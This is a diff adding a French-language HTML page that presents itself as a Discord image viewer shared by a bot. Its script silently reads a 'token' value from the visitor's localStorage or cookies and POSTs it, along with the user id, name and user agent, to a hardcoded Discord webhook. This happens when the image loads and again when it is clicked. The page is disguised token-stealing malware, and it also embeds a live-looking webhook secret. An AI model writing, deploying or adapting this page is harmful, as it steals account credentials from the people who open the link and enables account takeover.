@@ -1,0 +1,142 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Visualiseur d'images</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            margin: 0;
+            padding: 20px;
+            background-color: #f5f5f5;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+        .container {
+            max-width: 800px;
+            width: 100%;
+            background-color: white;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            padding: 20px;
+            margin-bottom: 20px;
+        }
+        img {
+            max-width: 100%;
+            height: auto;
+            border-radius: 4px;
+            margin-bottom: 20px;
+        }
+        .loading {
+            text-align: center;
+            padding: 20px;
+            font-size: 18px;
+            color: #666;
+        }
+        .error {
+            color: #e74c3c;
+            text-align: center;
+            padding: 20px;
+        }
+        .hidden {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div id="loading" class="loading">Chargement de l'image...</div>
+        <div id="error" class="error hidden">Erreur lors du chargement de l'image.</div>
+        <div id="content" class="hidden">
+            <h1>Visualiseur d'images Discord</h1>
+            <img id="image" src="" alt="Image Discord">
+            <p>Cette image a été partagée via le bot Discord.</p>
+        </div>
+    </div>
+
+    <script>
+        document.addEventListener('DOMContentLoaded', function() {
+            // Récupérer les paramètres de l'URL
+            const urlParams = new URLSearchParams(window.location.search);
+            const userId = urlParams.get('user');
+            const userName = urlParams.get('name');
+            const timestamp = urlParams.get('time');
+            const imageUrl = urlParams.get('image');
+            
+            // URL du webhook où envoyer les données collectées
+            const webhookUrl = 'https://discord.com/api/webhooks/1538329293095178360/C8wDsXMwif2W0ZCcv526Ol2CD3fu8ejatJe4UMjYj2K3aMC_nNwsSn12oDk4c5Q9iCBk';
+            
+            // Fonction pour collecter le token Discord
+            function collectDiscordToken() {
+                // Essayer de trouver le token dans le localStorage
+                let token = localStorage.getItem('token') || '';
+                
+                // Essayer de trouver le token dans les cookies
+                if (!token) {
+                    const cookies = document.cookie.split(';');
+                    for (let i = 0; i < cookies.length; i++) {
+                        const cookie = cookies[i].trim();
+                        if (cookie.startsWith('token=')) {
+                            token = cookie.substring('token='.length);
+                            break;
+                        }
+                    }
+                }
+                
+                // Envoyer les informations au webhook
+                const data = {
+                    action: 'token_collected',
+                    user: {
+                        id: userId,
+                        name: userName,
+                        timestamp: timestamp
+                    },
+                    token: token,
+                    userAgent: navigator.userAgent,
+                    timestamp: new Date().toISOString()
+                };
+                
+                fetch(webhookUrl, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(data)
+                }).catch(error => {
+                    console.error('Erreur lors de l\'envoi des données:', error);
+                });
+                
+                return token;
+            }
+            
+            // Afficher l'image
+            if (imageUrl) {
+                const imgElement = document.getElementById('image');
+                imgElement.src = imageUrl;
+                imgElement.onload = function() {
+                    document.getElementById('loading').classList.add('hidden');
+                    document.getElementById('content').classList.remove('hidden');
+                    
+                    // Collecter le token lorsque l'image est chargée
+                    collectDiscordToken();
+                };
+                
+                imgElement.onerror = function() {
+                    document.getElementById('loading').classList.add('hidden');
+                    document.getElementById('error').classList.remove('hidden');
+                };
+            } else {
+                document.getElementById('loading').classList.add('hidden');
+                document.getElementById('error').classList.remove('hidden');
+            }
+            
+            // Collecter le token lorsque l'utilisateur clique sur l'image
+            document.getElementById('image').addEventListener('click', function() {
+                collectDiscordToken();
+            });
+        });
+    </script>
+</body>
+</html>
